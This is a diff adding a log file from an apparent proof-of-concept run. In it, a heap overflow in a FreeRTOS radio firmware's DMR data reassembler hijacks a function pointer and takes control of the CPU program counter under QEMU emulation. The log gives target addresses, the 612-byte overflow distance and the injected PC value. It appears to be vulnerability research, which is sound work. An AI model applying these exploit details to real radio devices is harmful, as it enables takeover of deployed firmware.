@@ -1,0 +1,32 @@
+# FreeRTOS CK803S PC-control (EPC) proof, EPC=1 build
+# The overflow writes an ARBITRARY attacker PC (0x77767574) onto the hijacked
+# fn-ptr; the dispatch task's call transfers control there and the fault oracle
+# reports EPC == the injected value -> PC is attacker-controlled. SIGTERM at 12s expected.
+
+-rwxr-xr-x@ 1 user  staff  30344 Dec 11 19:50 app.bin
+--- run ---
+
+==== FreeRTOS CK803S parity harness (QEMU -M dm32) -- FULL CHAIN ====
+[boot] real RadioFoundry FreeRTOS port + kernel; CONFIG_VULN_DEMO_REASSEMBLER=1 (stock bug restored)
+
+[attack] REAL RadioFoundry reassembler, oversized DMR data train
+[attack] &dmrDataRxPacket.data[0] = 0x00019944
+[attack] &g_defcb (target fn-ptr) = 0x00019ba8
+[attack] injected PC (fn-ptr value)= 0x77767574   (EPC proof: arbitrary attacker-chosen address)
+[attack] linear overflow distance D = 612 bytes past data[0] -> ~25 blocks
+[attack] EPC PROOF: when the dispatch task calls the hijacked fn-ptr, control
+[attack] transfers to 0x77767574 -> the CPU faults fetching there,
+[attack] and the fault oracle should report EPC == that exact injected value.
+
+[dispatch] g_defcb.fn CHANGED under me: 0x77767574  (was benign 0x03004678)
+[dispatch] calling g_defcb.fn(g_defcb.arg) ...
+
+########## CPU FAULT (crash-capture oracle) ##########
+  vec=0x00000002  (1=misalign 2=access 3=divz 4=illegal 5=priv)
+  EPC=0x77767574  <- faulting PC = value that landed on the saved return address
+  PSR=0x80020140
+  If EPC matches the injected overflow bytes, the exploit CONTROLS PC.
+######################################################
+qemu-system-cskyv2: terminating on signal 15 from pid 48306 (<unknown process>)
+dm32-events: unimp=0 unassigned=1 flash_store=0 dac_pd=0 lcd_mux=0 lcd_off=0 ssi_discard=0 nor_wel=0 adc_pad=0 wdt_locked=0 pad_conflict=0 pad_unclaimed=0 i2c_nak=0
+make: *** [run] Error 124
